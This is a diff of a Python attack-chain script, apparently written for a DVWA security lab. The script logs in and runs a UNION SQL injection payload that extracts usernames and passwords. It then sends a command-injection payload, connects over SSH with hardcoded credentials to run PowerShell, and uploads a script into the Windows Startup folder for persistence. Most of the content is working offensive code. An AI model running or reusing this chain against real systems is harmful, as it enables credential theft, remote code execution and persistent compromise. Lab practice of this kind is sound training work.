@@ -2,8 +2,7 @@ import requests
 import paramiko
 import re
 
-dvwa = "http://100.116.182.91" # Possibly add a port number to the end
-#dvwa = "http://127.0.0.1:42001"
+dvwa = "http://100.116.182.91/dvwa"
 session = requests.Session()
 
 def attackchain(): 
@@ -18,6 +17,7 @@ def attackchain():
     pshell()
     print("Commiting startup attack")
     startup()
+    print("Done")
 
 
 def login():
@@ -56,11 +56,11 @@ def SQLi():
     token = capture(url)
     
     payload = {
-        "id": "1 'UNION SELECT user, password FROM users#", # if this doesn't work try... "' UNION SELECT "text1","text2";-- -&Submit=Submit"
+        "id": "1 'UNION SELECT user, password FROM users#",
         "Submit": "Submit"
     }
     
-    response = session.post(url, data = payload)
+    response = session.post(url, params = payload, data = payload)
     results = re.findall(r"<pre[^>]*>(.*?)</pre>", response.text, re.DOTALL)
 
     for i, result in enumerate(results, 1):
@@ -72,7 +72,7 @@ def cmdi():
     url = f"{dvwa}/vulnerabilities/exec/"
     
     payload = {
-        "ip": "127.0.0.1 ; whoami; hostname;",
+        "ip": "127.0.0.1 && whoami && hostname;",
         "Submit": "Submit"
     }
     
@@ -83,7 +83,7 @@ def cmdi():
 def pshell():
     client = paramiko.SSHClient()
     client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-    client.connect(hostname = "100.116.182.91", username = "admin", password = "password")
+    client.connect(hostname = "100.116.182.91", username = "labadmin", password = "MiniSOC2026!")
     stdin, stdout, stderr = client.exec_command("powershell.exe -Command Get-Process")
     print(stdout.read().decode())
     client.close()
@@ -91,7 +91,7 @@ def pshell():
 def startup():
     attackPath = "/home/kali/Desktop/hack.sh"
     transport = paramiko.Transport(("100.116.182.91", 22))
-    transport.connect(username = "admin", password = "password")
+    transport.connect(username = "labadmin", password = "MiniSOC2026!")
     with paramiko.SFTPClient.from_transport(transport) as sftp:
         sftp.put(attackPath, "C:/ProgramData/Microsoft/Windows/Start Menu/Programs/Startup/hack.sh")
     transport.close()
